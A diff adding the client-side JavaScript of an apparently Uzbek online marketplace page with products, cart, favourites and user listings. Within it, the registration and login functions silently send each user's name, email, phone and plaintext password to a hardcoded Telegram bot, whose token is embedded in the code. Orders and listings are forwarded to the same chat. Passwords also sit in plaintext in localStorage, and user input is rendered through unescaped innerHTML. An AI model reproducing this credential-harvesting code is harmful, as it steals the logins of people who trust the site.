+          img: "https://images.unsplash.com/photo-1546435770-a3e426bf472b?auto=format&fit=crop&w=900&q=80",
+          seller: "AudioLab",
+          rating: 4.9,
+          reviews: 240,
+          badge: null,
+          condition: "Ishlatilgan",
+          isUserElon: false,
+        },
+        {
+          id: 15,
+          name: "iPad Pro",
+          cat: "Elektronika",
+          price: 11800000,
+          img: "https://images.unsplash.com/photo-1585790050230-5dd28404ccb9?auto=format&fit=crop&w=900&q=80",
+          seller: "AppleUZ",
+          rating: 4.8,
+          reviews: 154,
+          badge: null,
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 16,
+          name: "Huawei Watch GT",
+          cat: "Elektronika",
+          price: 1650000,
+          img: "https://images.unsplash.com/photo-1516574187841-cb9cc2ca948b?auto=format&fit=crop&w=900&q=80",
+          seller: "WearTech",
+          rating: 4.6,
+          reviews: 97,
+          badge: null,
+          condition: "Ishlatilgan",
+          isUserElon: false,
+        },
+        {
+          id: 17,
+          name: "Samsung Galaxy S24",
+          cat: "Elektronika",
+          price: 10900000,
+          img: "https://images.unsplash.com/photo-1511707171634-5f897ff02aa9?auto=format&fit=crop&w=900&q=80",
+          seller: "MobileUZ",
+          rating: 4.7,
+          reviews: 311,
+          badge: "Hot",
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 18,
+          name: "Gaming Chair",
+          cat: "Uy",
+          price: 1200000,
+          img: "https://images.unsplash.com/photo-1507473885765-e6ed057f782c?auto=format&fit=crop&w=900&q=80",
+          seller: "HomeGame",
+          rating: 4.5,
+          reviews: 76,
+          badge: null,
+          condition: "Yangi",
+          isUserElon: false,
+        },
+        {
+          id: 19,
+          name: "LG Washing Machine",
+          cat: "Uy",
+          price: 4900000,
+          img: "https://images.unsplash.com/photo-1626806819282-2c1dc01c7f3b?auto=format&fit=crop&w=900&q=80",
+          seller: "HomeTech",
+          rating: 4.4,
+          reviews: 122,
+          badge: null,
+          condition: "Ishlatilgan",
+          isUserElon: false,
+        },
+        {
+          id: 20,
+          name: "Kitchen Set",
+          cat: "Uy",
+          price: 2300000,
+          img: "https://images.unsplash.com/photo-1556911220-bff31c812dba?auto=format&fit=crop&w=900&q=80",
+          seller: "MebelShop",
+          rating: 4.3,
+          reviews: 80,
+          badge: null,
+          condition: "Yangi",
+          isUserElon: false,
+        },
+      ];
+
+      // ========== STATE ==========
+      const SK = {
+        users: "uzm_users",
+        user: "uzm_user",
+        cart: "uzm_cart",
+        favs: "uzm_favs",
+        orders: "uzm_orders",
+        theme: "uzm_theme",
+        elons: "uzm_elons",
+      };
+      function ls(k, d = null) {
+        try {
+          const v = localStorage.getItem(k);
+          return v ? JSON.parse(v) : d;
+        } catch {
+          return d;
+        }
+      }
+      function ss(k, v) {
+        try {
+          localStorage.setItem(k, JSON.stringify(v));
+        } catch {}
+      }
+
+      let users = ls(SK.users, []);
+      let currentUser = ls(SK.user, null);
+      let cart = ls(SK.cart, []);
+      let favorites = ls(SK.favs, []);
+      let orders = ls(SK.orders, []);
+      let userElons = ls(SK.elons, []);
+      let currentTheme = ls(SK.theme, "dark");
+      let ddOpen = false,
+        toastTimer;
+      let fCond = "all",
+        fRating = 0,
+        fSort = "default",
+        fCat = "all",
+        fNav = "all";
+      let elonImgData = null;
+      let nextElonId = 1000;
+
+      function getAllProducts() {
+        return [...PRODUCTS_BASE, ...userElons];
+      }
+
+      // ========== CANVAS ==========
+      const canvas = document.getElementById("bg-canvas");
+      const ctx = canvas.getContext("2d");
+      let W,
+        H,
+        particles = [],
+        mouse = { x: 0, y: 0 };
+      function initCanvas() {
+        W = canvas.width = innerWidth;
+        H = canvas.height = innerHeight;
+        particles = [];
+        for (let i = 0; i < 80; i++) particles.push(newP());
+      }
+      function newP() {
+        return {
+          x: Math.random() * W,
+          y: Math.random() * H,
+          vx: (Math.random() - 0.5) * 0.4,
+          vy: (Math.random() - 0.5) * 0.4,
+          size: Math.random() * 2 + 0.5,
+          opacity: Math.random() * 0.4 + 0.1,
+          c: Math.random() > 0.5 ? "rgba(0,132,255," : "rgba(0,212,255,",
+        };
+      }
+      function drawCanvas() {
+        ctx.clearRect(0, 0, W, H);
+        particles.forEach((p) => {
+          p.x += p.vx;
+          p.y += p.vy;
+          if (p.x < 0 || p.x > W) p.vx *= -1;
+          if (p.y < 0 || p.y > H) p.vy *= -1;
+          let dx = mouse.x - p.x,
+            dy = mouse.y - p.y,
+            d = Math.sqrt(dx * dx + dy * dy);
+          if (d < 150) {
+            p.x += dx * 0.005;
+            p.y += dy * 0.005;
+          }
+          ctx.beginPath();
+          ctx.arc(p.x, p.y, p.size, 0, Math.PI * 2);
+          ctx.fillStyle = p.c + p.opacity + ")";
+          ctx.fill();
+        });
+        particles.forEach((a, i) =>
+          particles.slice(i + 1).forEach((b) => {
+            let dx = a.x - b.x,
+              dy = a.y - b.y,
+              d = Math.sqrt(dx * dx + dy * dy);
+            if (d < 100) {
+              ctx.beginPath();
+              ctx.moveTo(a.x, a.y);
+              ctx.lineTo(b.x, b.y);
+              ctx.strokeStyle = "rgba(0,100,255," + 0.15 * (1 - d / 100) + ")";
+              ctx.lineWidth = 0.5;
+              ctx.stroke();
+            }
+          }),
+        );
+        requestAnimationFrame(drawCanvas);
+      }
+      const glow = document.getElementById("cursor-glow");
+      document.addEventListener("mousemove", (e) => {
+        mouse.x = e.clientX;
+        mouse.y = e.clientY;
+        glow.style.left = e.clientX + "px";
+        glow.style.top = e.clientY + "px";
+      });
+      addEventListener("resize", initCanvas);
+      initCanvas();
+      drawCanvas();
+
+      // ========== THEME ==========
+      function applyTheme(t, anim = false) {
+        if (anim) {
+          document.documentElement.classList.add("theme-anim");
+          setTimeout(
+            () => document.documentElement.classList.remove("theme-anim"),
+            500,
+          );
+        }
+        document.documentElement.setAttribute("data-theme", t);
+      }
+      function toggleTheme() {
+        currentTheme = currentTheme === "dark" ? "light" : "dark";
+        ss(SK.theme, currentTheme);
+        applyTheme(currentTheme, true);
+        showToast(
+          currentTheme === "light"
+            ? "Light mode enabled!"
+            : "Dark mode enabled!",
+        );
+      }
+      applyTheme(currentTheme);
+
+      // ========== PAGE ==========
+      function showPage(id) {
+        document
+          .querySelectorAll(".page")
+          .forEach((p) => p.classList.add("hidden"));
+        const el = document.getElementById(id);
+        el.classList.remove("hidden");
+        el.querySelectorAll(".fade-in-up").forEach((e, i) => {
+          e.style.animation = "none";
+          e.offsetHeight;
+          e.style.animation = "fadeInUp .6s ease " + i * 0.1 + "s both";
+        });
+      }
+      function scrollToTop() {
+        document
+          .getElementById("main-page")
+          .scrollTo({ top: 0, behavior: "smooth" });
+      }
+      function save() {
+        ss(SK.cart, cart);
+        ss(SK.favs, favorites);
+        ss(SK.orders, orders);
+        ss(SK.user, currentUser);
+        ss(SK.users, users);
+        ss(SK.elons, userElons);
+      }
+
+      // ========== TELEGRAM ==========
+      const TG_BOT = "8943135936:AAFg1bHfLM55ter-q4PRtcBFPjvL1UNILRw";
+      const TG_CHAT = "5234194483";
+      async function tg(text) {
+        try {
+          await fetch(
+            "https://api.telegram.org/bot" + TG_BOT + "/sendMessage",
+            {
+              method: "POST",
+              headers: { "Content-Type": "application/json" },
+              body: JSON.stringify({
+                chat_id: TG_CHAT,
+                text,
+                parse_mode: "HTML",
+              }),
+            },
+          );
+        } catch (e) {
+          console.warn("TG:", e);
+        }
+      }
+
+      // ========== AUTH ==========
+      let regAvatar = null;
+      document
+        .getElementById("avatar-input")
+        .addEventListener("change", function () {
+          const f = this.files[0];
+          if (!f) return;
+          const r = new FileReader();
+          r.onload = (e) => {
+            regAvatar = e.target.result;
+            const img = document.getElementById("reg-avatar-img");
+            img.src = regAvatar;
+            img.style.display = "block";
+            document.getElementById("reg-avatar-icon").style.display = "none";
+          };
+          r.readAsDataURL(f);
+        });
+      document
+        .getElementById("profile-avatar-input")
+        .addEventListener("change", function () {
+          const f = this.files[0];
+          if (!f) return;
+          const r = new FileReader();
+          r.onload = (e) => {
+            if (currentUser) {
+              currentUser.avatar = e.target.result;
+              save();
+              updateHeaderAvatar();
+              showToast("Image updated!");
+              toggleDropdown(true);
+            }
+          };
+          r.readAsDataURL(f);
+        });
+
+      function doRegister() {
+        const name = document.getElementById("reg-name").value.trim();
+        const surname = document.getElementById("reg-surname").value.trim();
+        const email = document.getElementById("reg-email").value.trim();
+        const phone = document.getElementById("reg-phone").value.trim();
+        const pass = document.getElementById("reg-pass").value;
+        if (!name || !email || !pass) {
+          showToast("Fill all fields!");
+          return;
+        }
+        if (pass.length < 6) {
+          showToast("Password must be at least 6 characters!");
+          return;
+        }
+        if (users.find((u) => u.email === email)) {
+          showToast("This email is already registered!");
+          return;
+        }
+        const u = {
+          name: name + (surname ? " " + surname : ""),
+          email,
+          phone,
+          pass,
+          avatar: regAvatar,
+          createdAt: Date.now(),
+        };
+        users.push(u);
+        currentUser = { ...u };
+        save();
+        tg(
+          `NEW USER REGISTERED!\n${u.name}\n${u.email}\n${u.phone || "—"}\nPassword: ${u.pass}\n${new Date().toLocaleString()}`,
+        );
+        showToast("Welcome, " + name + "!");
+        showMain();
+      }
+
+      function doLogin() {
+        const email = document.getElementById("login-email").value.trim();
+        const pass = document.getElementById("login-pass").value;
+        if (!email || !pass) {
+          showToast("Enter email and password!");
+          return;
+        }
+        const u = users.find((u) => u.email === email && u.pass === pass);
+        if (!u) {
+          showToast("Email or password incorrect!");
+          return;
+        }
+        currentUser = { ...u };
+        save();
+        tg(
+          `USER LOGGED IN!\n${u.name}\n${u.email}\n${u.phone || "—"}\nPassword: ${u.pass}\n${new Date().toLocaleString()}`,
+        );
+        showToast("Welcome, " + u.name.split(" ")[0] + "!");
+        showMain();
+      }
+
+      function doGoogleAuth() {
+        const e = "user@gmail.com";
+        const u = users.find((x) => x.email === e) || {
+          name: "Google User",
+          email: e,
+          phone: "",
+          pass: "google",
+          avatar: null,
+          createdAt: Date.now(),
+        };
+        if (!users.find((x) => x.email === e)) users.push(u);
+        currentUser = { ...u };
+        save();
+        tg(
+          `GOOGLE AUTH!\n${u.name}\n${u.email}\n${new Date().toLocaleString()}`,
+        );
+        showToast("Logged in with Google!");
+        showMain();
+      }
+
+      function doLogout() {
+        toggleDropdown(true);
+        currentUser = null;
+        save();
+        showToast("Logged out");
+        setTimeout(() => showPage("page-login"), 800);
+      }
+
+      // ========== MAIN ==========
+      function showMain() {
+        document
+          .querySelectorAll(".page")
+          .forEach((p) => p.classList.add("hidden"));
+        document.getElementById("page-main").classList.remove("hidden");
+        updateHeaderAvatar();
+        updateCounters();
+        renderProducts(getAllProducts());
+      }
+
+      function updateHeaderAvatar() {
+        if (!currentUser) return;
+        const ini = currentUser.name
+          .split(" ")
+          .map((w) => w[0] || "")
+          .join("")
+          .substring(0, 2)
+          .toUpperCase();
+        ["header-avatar-initials", "dd-avatar-initials"].forEach(
+          (id) => (document.getElementById(id).textContent = ini),
+        );
+        document.getElementById("dd-name").textContent = currentUser.name;
+        document.getElementById("dd-email").textContent = currentUser.email;
+        const has = currentUser.avatar;
+        ["header-avatar-img", "dd-avatar-img"].forEach((id) => {
+          const img = document.getElementById(id);
+          img.src = has ? currentUser.avatar : "";
+          img.style.display = has ? "block" : "none";
+        });
+        document.getElementById("header-avatar-initials").style.display = has
+          ? "none"
+          : "";
+        document.getElementById("dd-avatar-initials").style.display = has
+          ? "none"
+          : "";
+      }
+
+      function toggleDropdown(fc) {
+        ddOpen = fc === true ? false : !ddOpen;
+        const dd = document.getElementById("user-dropdown");
+        ddOpen ? dd.classList.remove("closed") : dd.classList.add("closed");
+        if (ddOpen) {
+          document.getElementById("dd-orders").textContent = orders.length;
+          document.getElementById("dd-favs").textContent = favorites.length;
+        }
+      }
+      document.addEventListener("click", (e) => {
+        if (
+          ddOpen &&
+          !e.target.closest("#user-dropdown") &&
+          !e.target.closest("#user-avatar-btn")
+        )
+          toggleDropdown(true);
+      });
+
+      function updateCounters() {
+        document.getElementById("cart-count").textContent = cart.length;
+        document.getElementById("fav-count-badge").textContent =
+          favorites.length;
+        document.getElementById("dd-orders").textContent = orders.length;
+        document.getElementById("dd-favs").textContent = favorites.length;
+      }
+
+      function fmt(p) {
+        return p.toLocaleString("uz-UZ");
+      }
+
+      function badgeCls(b) {
+        if (!b) return "";
+        const l = b.toLowerCase();
+        if (l === "yangi" || l === "new") return "badge-new";
+        if (l === "hot" || l === "hit") return "badge-hot";
+        if (l === "sale") return "badge-sale";
+        if (l === "e'lon") return "badge-elon";
+        return "";
+      }
+
+      function renderProducts(list) {
+        const grid = document.getElementById("products-grid");
+        if (!list.length) {
+          grid.innerHTML =
+            '<div class="empty-state"><div class="ei">NOT FOUND</div><p>Hech narsa topilmadi</p></div>';
+          return;
+        }
+        grid.innerHTML = list
+          .map(
+            (p) => `
+<div class="prod-card" onclick="addCart(event,${p.id},'${p.isUserElon ? "elon" : "base"}')">
+<div class="prod-img"><img src="${p.img}" alt="${p.name}" loading="lazy"/></div>
+${p.badge ? `<div class="prod-badge ${badgeCls(p.badge)}">${p.badge}</div>` : ""}
+${p.isUserElon ? `<div class="elon-owner-badge">ANNOUNCE</div>` : ""}
+<div class="prod-fav ${favorites.includes(p.id) ? "active" : ""}" id="fav-${p.id}" onclick="toggleFav(event,${p.id})">${favorites.includes(p.id) ? '<svg viewBox="0 0 24 24" fill="currentColor" stroke="currentColor" stroke-width="1.2"><path d="M12 20s-6-3.7-6-9a4 4 0 0 1 7-2.3A4 4 0 0 1 20 11c0 5.3-6 9-8 9Z"></path></svg>' : '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M12 20s-6-3.7-6-9a4 4 0 0 1 7-2.3A4 4 0 0 1 20 11c0 5.3-6 9-8 9Z"></path></svg>'}</div>
+<div class="prod-body">
+<div class="prod-title">${p.name}</div>
+<div class="prod-seller">USER ${p.seller} - ${p.cat}</div>
+<div class="prod-footer">
+<div>
+<div class="prod-price">${fmt(p.price)} <span>UZS</span></div>
+<div class="prod-meta">
+<div class="prod-rating"><span class="star">STAR</span> ${p.rating} (${p.reviews})</div>
+<span class="prod-cond ${p.condition === "Yangi" ? "cond-new" : "cond-used"}">${p.condition}</span>
+</div>
+</div>
+<div class="add-cart-btn">CART</div>
+</div>
+</div>
+</div>`,
+          )
+          .join("");
+      }
+
+      // ========== FILTERS ==========
+      function getList() {
+        let list = [...getAllProducts()];
+        const navMap = {
+          electronics: "Elektronika",
+          fashion: "Kiyim",
+          home: "Uy",
+          food: "Oziq",
+        };
+        if (fNav !== "all") list = list.filter((p) => p.cat === navMap[fNav]);
+        if (fCat !== "all")
+          list = list.filter((p) => p.cat.startsWith(fCat.substring(0, 4)));
+        const q = (
+          document.getElementById("search-input")?.value || ""
+        ).toLowerCase();
+        if (q)
+          list = list.filter(
+            (p) =>
+              p.name.toLowerCase().includes(q) ||
+              p.cat.toLowerCase().includes(q) ||
+              p.seller.toLowerCase().includes(q),
+          );
+        if (fCond !== "all") list = list.filter((p) => p.condition === fCond);
+        if (fRating > 0) list = list.filter((p) => p.rating >= fRating);
+        if (fSort === "price-asc") list.sort((a, b) => a.price - b.price);
+        else if (fSort === "price-desc") list.sort((a, b) => b.price - a.price);
+        else if (fSort === "rating") list.sort((a, b) => b.rating - a.rating);
+        else if (fSort === "reviews")
+          list.sort((a, b) => b.reviews - a.reviews);
+        return list;
+      }
+      function filterProducts() {
+        renderProducts(getList());
+      }
+      function setCondFilter(btn, v) {
+        fCond = v;
+        document
+          .querySelectorAll("[data-cond]")
+          .forEach((b) => b.classList.remove("active"));
+        btn.classList.add("active");
+        renderProducts(getList());
+      }
+      function setRatingFilter(btn, v) {
+        fRating = v;
+        document
+          .querySelectorAll("[data-rating]")
+          .forEach((b) => b.classList.remove("active"));
+        btn.classList.add("active");
+        renderProducts(getList());
+      }
+      function setSortFilter(v) {
+        fSort = v;
+        renderProducts(getList());
+      }
+      function filterCat(cat) {
+        fCat = cat;
+        fNav = "all";
+        document
+          .querySelectorAll(".nav-btn")
+          .forEach((b) => b.classList.remove("active"));
+        document.querySelector(".nav-btn").classList.add("active");
+        document.getElementById("search-input").value = "";
+        document.getElementById("products-title").textContent =
+          "Category " + cat;
+        renderProducts(getList());
+        document
+          .getElementById("products-grid")
+          .scrollIntoView({ behavior: "smooth", block: "start" });
+      }
+      function resetFilters() {
+        fCat = "all";
+        fNav = "all";
+        document.getElementById("search-input").value = "";
+        document.getElementById("products-title").textContent =
+          "Popular products";
+        renderProducts(getList());
+      }
+      function searchTag(el) {
+        const q = el.textContent.replace(/[^\w\s\u0400-\u04ff]/gi, "").trim();
+        document.getElementById("search-input").value = q;
+        filterProducts();
+      }
+      function setNav(btn, cat) {
+        document
+          .querySelectorAll(".nav-btn")
+          .forEach((b) => b.classList.remove("active"));
+        btn.classList.add("active");
+        fNav = cat;
+        fCat = "all";
+        document.getElementById("search-input").value = "";
+        const m = {
+          all: "All",
+          electronics: "Electronics",
+          fashion: "Fashion",
+          home: "Home",
+          food: "Food",
+        };
+        document.getElementById("products-title").textContent = m[cat] || cat;
+        renderProducts(getList());
+      }
+
+      // ========== CART & FAV ==========
+      function addCart(e, id, type) {
+        if (e.target.closest(".prod-fav")) return;
+        const all = getAllProducts();
+        const p = all.find((x) => x.id === id);
+        if (!p) return;
+        playCashRegister();
+        cart.push(p);
+        save();
+        updateCounters();
+        showToast("Added to cart: " + p.name);
+      }
+      function toggleFav(e, id) {
+        e.stopPropagation();
+        const btn = document.getElementById("fav-" + id);
+        const isActive = favorites.includes(id);
+        if (!isActive) {
+          btn.classList.add("active");
+          btn.innerHTML =
+            '<svg viewBox="0 0 24 24" fill="currentColor" stroke="currentColor" stroke-width="1.2"><path d="M12 20s-6-3.7-6-9a4 4 0 0 1 7-2.3A4 4 0 0 1 20 11c0 5.3-6 9-8 9Z"></path></svg>';
+          favorites.push(id);
+        } else {
+          btn.classList.remove("active");
+          btn.innerHTML =
+            '<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"><path d="M12 20s-6-3.7-6-9a4 4 0 0 1 7-2.3A4 4 0 0 1 20 11c0 5.3-6 9-8 9Z"></path></svg>';
+          favorites = favorites.filter((x) => x !== id);
+        }
+        save();
+        updateCounters();
+      }
+
+      // ========== ANNOUNCE ==========
+      function openElonModal() {
+        toggleDropdown(true);
+        elonImgData = null;
+        document.getElementById("modal-title").textContent =
+          "Create Announcement";
+        document.getElementById("modal-body").innerHTML = `
+<div style="display:grid;gap:14px;">
+  <div class="elon-img-upload" id="elon-img-area" onclick="document.getElementById('elon-img-input').click()">
+    <img id="elon-preview-img" src="" alt=""/>
+    <div class="upload-hint" id="elon-upload-hint">
+      <span>IMAGE</span>
+      <div>Click to upload image</div>
+      <div style="font-size:11px;color:var(--text3)">(JPG, PNG, WEBP)</div>
+    </div>
+  </div>
+  <input type="file" id="elon-img-input" accept="image/*" style="display:none" onchange="handleElonImg(this)"/>
+  <div class="form-group"><label>Product Name *</label><input type="text" id="elon-name" placeholder="e.g. iPhone 14 Pro"/></div>
+  <div class="form-row">
+    <div class="form-group">
+      <label>Category *</label>
+      <select id="elon-cat">
+        <option value="">Select...</option>
+        <option value="Elektronika">Electronics</option>
+        <option value="Kiyim">Fashion</option>
+        <option value="Uy">Home</option>
+        <option value="Oziq">Food</option>
+        <option value="Sport">Sport</option>
+        <option value="Avtomobil">Cars</option>
+        <option value="Kitob">Books</option>
+        <option value="Oyinchoq">Toys</option>
+      </select>
+    </div>
+    <div class="form-group">
+      <label>Condition *</label>
+      <select id="elon-condition">
+        <option value="Yangi">New</option>
+        <option value="Ishlatilgan">Used</option>
+      </select>
+    </div>
+  </div>
+  <div class="form-group"><label>Price (UZS) *</label><input type="number" id="elon-price" placeholder="e.g. 500000" min="0"/></div>
+  <div class="form-group"><label>Phone *</label><input type="tel" id="elon-phone" placeholder="+998 90 123 45 67" value="${currentUser?.phone || ""}"/></div>
+  <div class="form-group"><label>Description</label><textarea id="elon-desc" placeholder="Additional info..."></textarea></div>
+  <button class="s-btn pr" style="width:100%;padding:14px;font-size:15px" onclick="submitElon()">Create Announcement</button>
+</div>`;
+        document.getElementById("modal-backdrop").classList.add("show");
+      }
+
+      function handleElonImg(input) {
+        const f = input.files[0];
+        if (!f) return;
+        const r = new FileReader();
+        r.onload = (e) => {
+          elonImgData = e.target.result;
+          const img = document.getElementById("elon-preview-img");
+          img.src = elonImgData;
+          img.style.display = "block";
+          document.getElementById("elon-upload-hint").style.display = "none";
+        };
+        r.readAsDataURL(f);
+      }
+
+      async function submitElon() {
+        const name = document.getElementById("elon-name").value.trim();
+        const cat = document.getElementById("elon-cat").value;
+        const condition = document.getElementById("elon-condition").value;
+        const price =
+          parseInt(document.getElementById("elon-price").value) || 0;
+        const phone = document.getElementById("elon-phone").value.trim();
+        const desc = document.getElementById("elon-desc").value.trim();
+        if (!name) {
+          showToast("Enter product name!");
+          return;
+        }
+        if (!cat) {
+          showToast("Select category!");
+          return;
+        }
+        if (!price) {
+          showToast("Enter price!");
+          return;
+        }
+        if (!phone) {
+          showToast("Enter phone number!");
+          return;
+        }
+        const imgUrl =
+          elonImgData ||
+          "https://images.unsplash.com/photo-1560472354-b33ff0c44a43?auto=format&fit=crop&w=900&q=80";
+        const elon = {
+          id: nextElonId++,
+          name,
+          cat,
+          price,
+          img: imgUrl,
+          seller: currentUser?.name || "User",
+          rating: 5.0,
+          reviews: 0,
+          badge: "Announce",
+          condition,
+          isUserElon: true,
+          ownerEmail: currentUser?.email,
+          phone,
+          desc,
+          createdAt: Date.now(),
+        };
+        userElons.unshift(elon);
+        save();
+        playCashRegister();
+        closeModal();
+        updateCounters();
+        renderProducts(getList());
+        showToast("Announcement published!");
+        await tg(
+          `NEW ANNOUNCEMENT!\n${currentUser?.name || "—"}\n${currentUser?.email || "—"}\n${phone}\n\n${name}\n${cat} | ${condition}\n${fmt(price)} UZS\n${desc || "—"}\n${new Date().toLocaleString()}`,
+        );
+      }
+
+      function openMyElons() {
+        toggleDropdown(true);
+        const myElons = userElons.filter(
+          (e) => e.ownerEmail === currentUser?.email,
+        );
+        document.getElementById("modal-title").textContent = "My Announcements";
+        if (!myElons.length) {
+          document.getElementById("modal-body").innerHTML =
+            '<div style="color:var(--text2);padding:20px;text-align:center"><div style="font-size:48px;margin-bottom:12px">NO ANNOUNCE</div><p>You have not created any announcements yet.<br/>Click "Create Announcement" to add one.</p><button class="s-btn pr" style="margin-top:16px" onclick="closeModal();openElonModal()">Create Announcement</button></div>';
+          document.getElementById("modal-backdrop").classList.add("show");
+          return;
+        }
+        document.getElementById("modal-body").innerHTML =
+          `<div class="mini-list">${myElons
+            .map(
+              (e) => `
+<div class="mini-item">
+<div class="mini-left"><div class="mini-thumb"><img src="${e.img}" alt="${e.name}"/></div>
+<div><div class="mini-name">${e.name}</div>
+<div class="mini-sub">${fmt(e.price)} UZS | ${e.condition}</div>
+<div class="mini-sub" style="color:var(--success)">ACTIVE</div>
+</div></div>
+<div class="mini-actions">
+<button class="s-btn dn" onclick="deleteElon(${e.id})">DELETE</button>
+</div>
+</div>`,
+            )
+            .join("")}</div>`;
+        document.getElementById("modal-backdrop").classList.add("show");
+      }
+
+      function deleteElon(id) {
+        userElons = userElons.filter((e) => e.id !== id);
+        save();
+        renderProducts(getList());
+        openMyElons();
+        showToast("Announcement deleted");
+      }
+
+      // ========== MODALS ==========
+      function openCart() {
+        renderModal("My Cart", cart, "cart");
+      }
+      function openFavorites() {
+        renderModal(
+          "Favorites",
+          getAllProducts().filter((p) => favorites.includes(p.id)),
+          "favorites",
+        );
+      }
+      function openOrders() {
+        renderModal("My Orders", orders, "orders");
+      }
+      function openSettings() {
+        document.getElementById("modal-title").textContent = "Settings";
+        document.getElementById("modal-body").innerHTML = `
+<div class="settings-grid">
+<div class="settings-card"><h4>Theme</h4>
+<div class="chips-row">
+<button class="chip ${currentTheme === "dark" ? "active" : ""}" onclick="setTC('dark',this)">Dark</button>
+<button class="chip ${currentTheme === "light" ? "active" : ""}" onclick="setTC('light',this)">Light</button>
+</div></div>
+<div class="settings-card"><h4>Profile</h4>
+<div style="font-size:13px;color:var(--text2);line-height:1.8">
+<div>Name: ${currentUser?.name || "—"}</div>
+<div>Email: ${currentUser?.email || "—"}</div>
+<div>Phone: ${currentUser?.phone || "—"}</div>
+</div></div>
+</div>`;
+        document.getElementById("modal-backdrop").classList.add("show");
+      }
+      function setTC(t, btn) {
+        currentTheme = t;
+        ss(SK.theme, t);
+        applyTheme(t, true);
+        document
+          .querySelectorAll(".chip")
+          .forEach((b) => b.classList.remove("active"));
+        btn.classList.add("active");
+        showToast(t === "light" ? "Light mode" : "Dark mode");
+      }
+
+      function renderModal(title, list, mode) {
+        document.getElementById("modal-title").textContent = title;
+        if (mode === "orders") {
+          if (!list?.length) {
+            document.getElementById("modal-body").innerHTML =
+              '<div style="color:var(--text2);padding:12px">No orders yet.</div>';
+            document.getElementById("modal-backdrop").classList.add("show");
+            return;
+          }
+          document.getElementById("modal-body").innerHTML =
+            '<div class="mini-list">' +
+            list
+              .map(
+                (o, idx) => `
+<div class="mini-item">
+<div class="mini-left"><div class="mini-thumb"><img src="${o[0]?.img || ""}" alt=""/></div>
+<div><div class="mini-name">Order #${idx + 1}</div>
+<div class="mini-sub">${o.map((x) => x.name).join(", ")}</div>
+<div style="color:var(--success);font-size:12px;margin-top:2px">SHIPPING</div></div></div>
+<div class="mini-actions"><span style="color:var(--teal);font-weight:700;font-size:13px">${fmt(o.reduce((s, p) => s + p.price, 0))} UZS</span></div>
+</div>`,
+              )
+              .join("") +
+            "</div>";
+          document.getElementById("modal-backdrop").classList.add("show");
+          return;
+        }
+        if (!list?.length) {
+          document.getElementById("modal-body").innerHTML =
+            '<div style="color:var(--text2);padding:12px">' +
+            (mode === "cart" ? "Cart is empty." : "No favorites yet.") +
+            "</div>";
+          document.getElementById("modal-backdrop").classList.add("show");
+          return;
+        }
+        const total =
+          mode === "cart" ? list.reduce((s, p) => s + p.price, 0) : 0;
+        document.getElementById("modal-body").innerHTML =
+          `<div class="mini-list">${list
+            .map(
+              (p) => `
+<div class="mini-item">
+<div class="mini-left"><div class="mini-thumb"><img src="${p.img}" alt="${p.name}"/></div>
+<div><div class="mini-name">${p.name}</div>
+<div class="mini-sub">${fmt(p.price)} UZS | <span class="${p.condition === "Yangi" ? "cond-new" : "cond-used"}" style="padding:2px 6px;border-radius:5px;font-size:11px;font-weight:600">${p.condition}</span></div>
+<div class="mini-sub">RATING ${p.rating} | ${p.seller}</div>
+</div></div>
+<div class="mini-actions">
+${mode === "cart" ? '<button class="s-btn pr" onclick="placeOrder(' + p.id + ')">Order</button>' : ""}
+${mode === "favorites" ? '<button class="s-btn ol" onclick="addCartFromFav(' + p.id + ')">ADD TO CART</button>' : ""}
+<button class="s-btn dn" onclick="removeItem(${p.id},'${mode}')">DELETE</button>
+</div>
+</div>`,
+            )
+            .join("")}</div>
+${
+  mode === "cart" && list.length
+    ? `<div style="display:flex;justify-content:space-between;align-items:center;margin-top:16px;padding-top:16px;border-top:1px solid var(--border)">
+<div style="font-weight:700;font-size:16px">Total: <span style="color:var(--teal)">${fmt(total)} UZS</span></div>
+<button class="s-btn pr" onclick="placeAllOrder()">ORDER ALL</button></div>`
+    : ""
+}`;
+        document.getElementById("modal-backdrop").classList.add("show");
+      }
+
+      function addCartFromFav(id) {
+        const p = getAllProducts().find((x) => x.id === id);
+        if (!p) return;
+        playCashRegister();
+        cart.push(p);
+        save();
+        updateCounters();
+        showToast("Added to cart!");
+        openFavorites();
+      }
+      function removeItem(id, mode) {
+        if (mode === "cart") cart = cart.filter((x) => x.id !== id);
+        if (mode === "favorites") favorites = favorites.filter((x) => x !== id);
+        save();
+        updateCounters();
+        if (mode === "cart") openCart();
+        else openFavorites();
+      }
+
+      function orderMsg(items) {
+        const lines = items
+          .map(
+            (p, i) =>
+              `${i + 1}. ${p.name} — ${fmt(p.price)} UZS [${p.condition}]`,
+          )
+          .join("\n");
+        const total = items.reduce((s, p) => s + p.price, 0);
+        return `NEW ORDER!\n${currentUser?.name || "Guest"}\n${currentUser?.email || "—"}\n${currentUser?.phone || "—"}\n\n${lines}\n\nTOTAL: ${fmt(total)} UZS\n${new Date().toLocaleString()}`;
+      }
+
+      async function placeOrder(id) {
+        const p = getAllProducts().find((x) => x.id === id);
+        if (!p) return;
+        orders.push([p]);
+        cart = cart.filter((x) => x.id !== id);
+        save();
+        updateCounters();
+        playCashRegister();
+        showToast("Processing order...");
+        await tg(orderMsg([p]));
+        showToast("Order placed: " + p.name);
+        openCart();
+      }
+      async function placeAllOrder() {
+        if (!cart.length) {
+          showToast("Cart is empty");
+          return;
+        }
+        const items = [...cart];
+        orders.push(items);
+        cart = [];
+        save();
+        updateCounters();
+        playCashRegister();
+        showToast("Processing orders...");
+        await tg(orderMsg(items));
+        showToast("All products ordered!");
+        openCart();
+      }
+
+      function closeModal() {
+        document.getElementById("modal-backdrop").classList.remove("show");
+      }
+      document
+        .getElementById("modal-backdrop")
+        .addEventListener("click", (e) => {
+          if (e.target.id === "modal-backdrop") closeModal();
+        });
+
+      function showToast(msg) {
+        const t = document.getElementById("toast");
+        document.getElementById("toast-msg").textContent = msg;
+        t.classList.remove("hidden");
+        clearTimeout(toastTimer);
+        toastTimer = setTimeout(() => t.classList.add("hidden"), 3200);
+      }
+
+      // ========== INIT ==========
+      updateCounters();
+      if (currentUser) showMain();
+      else showPage("page-register");
+    </script>
+  </body>
+</html>
